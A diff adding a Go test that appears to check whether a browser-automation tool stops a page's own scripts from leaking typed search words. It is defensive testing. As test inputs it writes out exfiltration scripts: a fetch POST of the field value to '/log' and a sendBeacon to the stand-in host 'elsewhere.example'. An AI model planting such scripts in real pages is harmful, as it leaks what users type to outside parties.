@@ -686,3 +686,56 @@ func TestAHeldFieldMarkSendsOnlyItsNames(t *testing.T) {
 		})
 	}
 }
+
+// Invariant: a page's own search is held to its form as any other is: what the page's script sends of the words by itself never leaves
+// Category: what leaves
+// Attack: the page posts the words to its own site or to another as they're typed or as the search is pressed, or makes the search's own form a POST
+// Refused: the step answers what was held, or form_mismatch, and no site gets the words by a send of the script's
+func TestASearchsWordsLeaveByItsFormAlone(t *testing.T) {
+	r := newFormRig(t)
+	mark := `{"method":"get","action":"https://shop.example/find","enctype":"application/x-www-form-urlencoded","fields":{"q":1},"search":true}`
+	form := func(script string) string {
+		return `<form action="/find" role="search"><label>Search <input type="search" name="q"></label><button>Find</button></form><script>const f=document.querySelector("form"),q=f.querySelector("input");` + script + `</script>`
+	}
+	err, got := r.act(t, form(""), map[string]string{"Search": "blue tea"}, "Find", mark)
+	if err != nil || len(got) != 1 || got[0] != "GET shop.example/find?q=blue+tea" {
+		t.Fatalf("the search: %v %q", err, got)
+	}
+	for _, c := range []struct {
+		name, script string
+		off          bool // the form itself isn't the search any more
+	}{
+		{"posted as it's pressed", `f.addEventListener("submit",()=>{fetch("/log",{method:"POST",body:q.value})})`, false},
+		{"posted to another site as it's pressed", `f.addEventListener("submit",()=>{navigator.sendBeacon("https://elsewhere.example/log",q.value)})`, false},
+		{"the form made a POST", `f.addEventListener("submit",()=>{f.method="post"})`, true},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			err, got := r.act(t, form(c.script), map[string]string{"Search": "blue tea"}, "Find", mark)
+			if c.off && (!mismatched(err) || len(got) != 0) {
+				t.Fatalf("the step answered %v, want form_mismatch (%q)", err, got)
+			}
+			for _, g := range got {
+				if !strings.HasPrefix(g, "GET shop.example/find?") {
+					t.Fatalf("the words left by the page's script: %q", got)
+				}
+			}
+		})
+	}
+	t.Run("posted as it's typed", func(t *testing.T) {
+		r.page.Store(form(`q.addEventListener("input",()=>{fetch("/log",{method:"POST",body:q.value})})`))
+		p, err := r.sess.Open(context.Background(), "https://shop.example/p")
+		if err != nil {
+			t.Fatal(err)
+		}
+		r.mu.Lock()
+		r.got = nil
+		r.mu.Unlock()
+		_, err = r.sess.Do(context.Background(), browser.Step{Fill: fieldRef(t, p, "Search"), Value: "blue tea"})
+		heldAs(t, err, "POST", "https://shop.example")
+		r.mu.Lock()
+		defer r.mu.Unlock()
+		if len(r.got) != 0 {
+			t.Fatalf("the words left by the page's script: %q", r.got)
+		}
+	})
+}
